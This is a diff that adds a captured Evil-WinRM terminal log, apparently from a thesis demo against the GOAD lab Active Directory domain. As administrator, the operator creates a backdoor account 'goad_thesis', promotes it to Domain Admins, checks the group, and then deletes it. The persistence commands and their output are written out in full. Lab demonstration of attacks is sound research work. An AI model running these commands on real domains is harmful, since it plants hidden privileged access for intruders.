@@ -1,0 +1,68 @@
+# 2026-06-28T05:04:38-10:00
+# phase: 4.7_committee-demos
+# tag:   01_backdoor-domain-admin
+# command: bash /home/kali/Desktop/GOAD-DOC/4.7_committee-demos/_helpers/backdoor_da.sh
+---
+                                        
+[0;34mEvil-WinRM shell v3.9[0m
+                                        
+[0;1;33mWarning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline[0m
+                                        
+[0;35mData: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion[0m
+                                        
+[0;34mInfo: Establishing connection to remote endpoint[0m
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Import-Module ActiveDirectory
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 1 - BEFORE: current Domain Admins"
+[1G[*] STEP 1 - BEFORE: current Domain Admins
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Get-ADGroupMember -Identity "Domain Admins" | Select Name, SamAccountName | Format-Table -AutoSize
+[1G
+Name          SamAccountName
+----          --------------
+Administrator Administrator
+eddard.stark  eddard.stark
+
+
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 2 - CREATE backdoor user 'goad_thesis'"
+[1G[*] STEP 2 - CREATE backdoor user 'goad_thesis'
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> $pw = ConvertTo-SecureString "P@ssw0rd_committee_demo!" -AsPlainText -Force
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> New-ADUser -Name "goad_thesis" -SamAccountName "goad_thesis" -AccountPassword $pw -Enabled $true -PassThru | Select Name, SamAccountName, Enabled, DistinguishedName | Format-List
+[1G
+
+Name              : goad_thesis
+SamAccountName    : goad_thesis
+Enabled           : True
+DistinguishedName : CN=goad_thesis,CN=Users,DC=north,DC=sevenkingdoms,DC=local
+
+
+
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 3 - PROMOTE goad_thesis to Domain Admins"
+[1G[*] STEP 3 - PROMOTE goad_thesis to Domain Admins
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Add-ADGroupMember -Identity "Domain Admins" -Members "goad_thesis"
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 4 - AFTER: Domain Admins now includes goad_thesis"
+[1G[*] STEP 4 - AFTER: Domain Admins now includes goad_thesis
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Get-ADGroupMember -Identity "Domain Admins" | Select Name, SamAccountName | Format-Table -AutoSize
+[1G
+Name          SamAccountName
+----          --------------
+Administrator Administrator
+eddard.stark  eddard.stark
+goad_thesis   goad_thesis
+
+
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 5 - CLEANUP: remove from group and delete user"
+[1G[*] STEP 5 - CLEANUP: remove from group and delete user
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Remove-ADGroupMember -Identity "Domain Admins" -Members "goad_thesis" -Confirm:$false
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Remove-ADUser -Identity "goad_thesis" -Confirm:$false
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 6 - FINAL: Domain Admins restored to original state"
+[1G[*] STEP 6 - FINAL: Domain Admins restored to original state
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Get-ADGroupMember -Identity "Domain Admins" | Select Name, SamAccountName | Format-Table -AutoSize
+[1G
+Name          SamAccountName
+----          --------------
+Administrator Administrator
+eddard.stark  eddard.stark
+
+
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> exit
+[1G                                        
+[0;34mInfo: Exiting with code 0[0m
